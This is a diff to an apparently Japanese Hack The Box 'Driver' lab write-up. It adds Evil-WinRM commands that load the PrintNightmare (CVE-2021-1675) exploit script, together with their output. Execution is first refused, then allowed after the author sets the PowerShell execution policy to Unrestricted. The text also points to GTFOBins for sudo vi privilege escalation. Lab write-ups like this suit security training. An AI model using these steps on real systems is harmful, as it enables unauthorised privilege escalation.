@@ -311,6 +311,25 @@ mq$ mv CVE-2021-1675 invoke-nightmare
 *Evil-WinRM* PS C:\Users\tony\Documents> upload /home/kali/htb/driver/evil-winrm/invoke-nightmare/CVE-2021-1675.ps1
 ```
 
+
+実行ポリシーにより、スクリプトのインポートを拒否されたが、
+URL先の説明をもとに、実行ポリシーを変更することで、実行できた。
+```
+*Evil-WinRM* PS C:\Users\tony\Documents> Import-Module ./CVE-2021-1675.ps1
+File C:\Users\tony\Documents\CVE-2021-1675.ps1 cannot be loaded because running scripts is disabled on this system. For more information, see about_Execution_Policies at http://go.microsoft.com/fwlink/?LinkID=135170.
+At line:1 char:1
++ Import-Module ./CVE-2021-1675.ps1
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : SecurityError: (:) [Import-Module], PSSecurityException
+    + FullyQualifiedErrorId : UnauthorizedAccess,Microsoft.PowerShell.Commands.ImportModuleCommand
+
+*Evil-WinRM* PS C:\Users\tony\Documents> Get-ExecutionPolicy
+Restricted
+*Evil-WinRM* PS C:\Users\tony\Documents> Set-ExecutionPolicy -Scope CurrentUser Unrestricted
+*Evil-WinRM* PS C:\Users\tony\Documents> Get-ExecutionPolicy
+Unrestricted
+```
+
 ### viの権限昇格
 [viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
 [GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
